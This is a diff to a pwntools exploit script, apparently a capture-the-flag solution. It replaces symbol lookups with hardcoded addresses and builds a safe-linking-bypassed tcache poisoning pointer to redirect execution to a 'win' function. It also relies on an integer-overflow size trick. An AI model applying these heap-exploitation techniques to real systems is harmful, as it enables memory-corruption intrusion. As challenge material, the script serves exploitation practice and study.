@@ -12,6 +12,8 @@ context.log_level = args.LOG or "info"
 
 KODE = b"LETMEIN"
 JUMLAH_ANGGOTA = 683  # 683 * 96 == 65568 -> (short) 32
+MAINTENANCE_MODE = 0x405088
+WIN = 0x401337
 
 
 def start():
@@ -98,9 +100,9 @@ def run_once():
     heap_key = u64(leak[:8].ljust(8, b"\x00"))
     log.info("safe-linking key = %#x", heap_key)
 
-    fake_chunk = exe.sym["maintenance_mode"] & ~0xf
-    offset = exe.sym["maintenance_mode"] - fake_chunk
-    win = exe.sym["aktifkan_maintenance_mode"]
+    fake_chunk = MAINTENANCE_MODE & ~0xf
+    offset = MAINTENANCE_MODE - fake_chunk
+    win = WIN
     poison = p64(fake_chunk ^ heap_key)
 
     if b"\n" in poison:
